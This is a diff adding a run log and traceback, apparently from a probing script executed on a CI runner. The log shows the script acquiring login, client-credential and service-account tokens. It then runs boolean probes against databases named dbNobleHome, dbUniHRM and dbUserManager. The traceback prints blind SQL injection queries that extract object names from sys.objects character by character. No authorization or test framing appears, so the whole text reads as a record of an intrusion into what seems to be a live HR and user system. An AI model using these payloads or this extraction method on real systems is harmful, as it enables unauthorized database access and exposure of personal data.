@@ -1,0 +1,29 @@
+[20865][   0.0s] PHASE0 guid_sha8=35bb77c9 u1_sha8=bdd156b3 u2_sha8=19fbe40f w1_email_sha8=11b204de w1_email_len=24 w1_phone_sha8=bdd156b3
+[20865][   2.0s] LOGINTOKEN http=200 len=222 md5=c25a60cce271 rc=0
+[20865][   2.0s] CLIENT_CRED cid_len=21 csec_len=32 ok=True
+[20865][   3.4s] SA_TOKEN http=200 len=2054 got=True tok_len=1909
+[20865][   3.4s] W1ROW_UNAME_LEN 15
+[20865][   3.4s] U2_EMAIL_LEN 25
+[20865][   3.4s] SD_RID 373576369
+[20865][   3.4s] SD_NAME_LEN 11
+[20865][  33.4s] DIC h_xdb_dbNobleHome len=0 http=0 md5=d41d8cd98f00 bool=None
+[20865][  65.6s] DIC h_xdb_dbUniHRM len=0 http=0 md5=d41d8cd98f00 bool=None
+[20865][  65.6s] I_RID3 1422628111
+[20865][  65.6s] I_R3_NAMELEN 20
+[20865][  68.7s] DIC i_r3_name_len_m20 len=11860 http=200 md5=d6fd2e69b3bf bool=True
+[20865][  71.7s] DIC i_r3_name_len_m18 len=259 http=200 md5=8aa76102815f bool=False
+[20865][  74.6s] DIC i_r3_name_len_m19 len=259 http=200 md5=8aa76102815f bool=False
+[20865][  74.6s] FATAL KeyError:'i_r3_name'
+[20865][  74.6s] Traceback (most recent call last):
+  File "/home/runner/work/Test/Test/probe_21148.py", line 1013, in <module>
+    main()
+    ~~~~^^
+  File "/home/runner/work/Test/Test/probe_21148.py", line 851, in main
+    nm = solve_str('i_r3_name', "(SELECT LEN(name) FROM [dbUserManager].sys.objects WHERE object_id=%d)" % rid3,
+                   "(SELECT ASCII(SUBSTRING(name,%%d,1)) FROM [dbUserManager].sys.objects WHERE object_id=%d)" % rid3,
+                   1, 64, 32, 126, 40)
+  File "/home/runner/work/Test/Test/probe_21148.py", line 365, in solve_str
+    R['solve'][key]['len'] = L
+    ~~~~~~~~~~^^^^^
+KeyError: 'i_r3_name'
+
